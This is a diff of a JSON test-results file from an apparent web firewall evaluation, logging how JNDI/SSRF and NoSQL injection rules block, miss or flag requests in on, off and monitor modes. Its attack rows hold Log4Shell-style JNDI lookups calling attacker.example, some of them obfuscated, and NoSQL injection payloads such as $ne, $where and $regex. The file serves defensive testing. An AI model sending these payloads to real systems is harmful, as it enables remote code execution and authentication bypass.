+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "${${upper:j}ndi:ldaps://attacker.example/a}",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "${j${k8s:k5:-ND}i:ldap://attacker.example/a}",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "${j${k8s:k5:-ND}i:ldap://attacker.example/a}",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "${price}",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "${price}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "$5 total",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "$5 total",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Java course",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Java course",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "JNDI tutorial",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "JNDI tutorial",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${jndi:ldap://attacker.example/a}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "JNDI-001",
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${jndi:ldap://attacker.example/a}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "JNDI-001",
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${${lower:j}ndi:ldap://attacker.example/a}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "JNDI-001",
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${${lower:j}ndi:ldap://attacker.example/a}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "JNDI-001",
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${${::-j}${::-n}${::-d}${::-i}:rmi://attacker.example/a}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "JNDI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${${::-j}${::-n}${::-d}${::-i}:rmi://attacker.example/a}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "JNDI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${jndi:dns://attacker.example/a}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "JNDI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${jndi:dns://attacker.example/a}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "JNDI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${${upper:j}ndi:ldaps://attacker.example/a}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "JNDI-001",
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${${upper:j}ndi:ldaps://attacker.example/a}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "JNDI-001",
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${j${k8s:k5:-ND}i:ldap://attacker.example/a}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "JNDI-001",
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${j${k8s:k5:-ND}i:ldap://attacker.example/a}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "JNDI-001",
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "${price}",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "${price}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "$5 total",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "$5 total",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Java course",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Java course",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "JNDI tutorial",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "JNDI tutorial",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    }
+   ]
+  },
+  {
+   "key": "nosql_injection",
+   "title": "NoSQL Injection Protection",
+   "rule": "NOSQL-001",
+   "attacks_total": 14,
+   "blocked_on": 14,
+   "passed_off": 14,
+   "monitor_passed_and_logged": 14,
+   "benign_total": 8,
+   "false_positives_on": 0,
+   "missed": [],
+   "caught_by_others_off": [],
+   "false_positive_payloads": [],
+   "rows": [
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "$ne",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "$ne",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "username[$ne]=admin",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "username[$ne]=admin",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "{\"$where\": \"this.password.length > 0\"}",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "{\"$where\": \"this.password.length > 0\"}",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "{\"$regex\": \"^adm\"}",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "{\"$regex\": \"^adm\"}",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "';return true;var x='",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "';return true;var x='",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "{\"password\": {\"$gt\": \"\"}}",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "{\"password\": {\"$gt\": \"\"}}",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "db.users.find()",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "db.users.find()",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "$5 menu",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "$5 menu",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Price in $",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Price in $",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "return policy",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "return policy",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "this is good",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "this is good",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "$ne",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "$ne",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "username[$ne]=admin",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "username[$ne]=admin",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "{\"$where\": \"this.password.length > 0\"}",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "{\"$where\": \"this.password.length > 0\"}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "{\"$regex\": \"^adm\"}",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "{\"$regex\": \"^adm\"}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "';return true;var x='",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "';return true;var x='",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "{\"password\": {\"$gt\": \"\"}}",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "{\"password\": {\"$gt\": \"\"}}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "db.users.find()",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "db.users.find()",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "$5 menu",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "$5 menu",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Price in $",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Price in $",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "return policy",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "return policy",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "this is good",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "this is good",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "$ne",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "$ne",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "username[$ne]=admin",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "username[$ne]=admin",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "{\"$where\": \"this.password.length > 0\"}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "{\"$where\": \"this.password.length > 0\"}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "{\"$regex\": \"^adm\"}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "{\"$regex\": \"^adm\"}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "';return true;var x='",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "';return true;var x='",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "{\"password\": {\"$gt\": \"\"}}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "{\"password\": {\"$gt\": \"\"}}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "db.users.find()",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "db.users.find()",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "NOSQL-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "$5 menu",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "$5 menu",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Price in $",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Price in $",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "return policy",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "return policy",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "this is good",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "this is good",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    }
+   ]
+  },
+  {
    "key": "suspicious_headers",
    "title": "Suspicious Header Detection",
    "rule": "HEADER-001",
@@ -3208,6 +8541,9 @@
    "benign_total": 3,
    "false_positives_on": 0,
    "missed": [],
+   "caught_by_others_off": [
+    "HTTP-001"
+   ],
    "false_positive_payloads": [],
    "rows": [
     {
@@ -3558,13 +8894,47 @@
    "works": true
   },
   {
+   "key": "credential_leak",
+   "title": "Credential Leak Prevention",
+   "rule": "LEAK-001",
+   "on": {
+    "status": 502,
+    "rules": [
+     "LEAK-001"
+    ],
+    "decision": "blocked",
+    "logged": true
+   },
+   "off": {
+    "status": 200,
+    "rules": [],
+    "decision": "allowed",
+    "logged": true
+   },
+   "monitor": {
+    "status": 200,
+    "rules": [
+     "LEAK-001"
+    ],
+    "decision": "detected",
+    "logged": true
+   },
+   "on_clean_menu": {
+    "status": 200,
+    "rules": [],
+    "decision": "allowed",
+    "logged": true
+   },
+   "works": true
+  },
+  {
    "key": "event_logging",
    "title": "Security Event Logging",
    "rule": "-",
    "on_attack_logged": true,
    "off_attack_status": 403,
    "off_attack_logged": false,
-   "audit_rows_still_recorded": 108,
+   "audit_rows_still_recorded": 204,
    "works": true
   },
   {
@@ -3668,9 +9038,9 @@
   }
  ],
  "latency": {
-  "all_on_median_ms": 104.39,
-  "all_on_p95_ms": 125.02,
-  "disabled_median_ms": 62.82,
-  "disabled_p95_ms": 72.57
+  "all_on_median_ms": 130.4,
+  "all_on_p95_ms": 145.77,
+  "disabled_median_ms": 69.49,
+  "disabled_p95_ms": 77.93
  }
 }
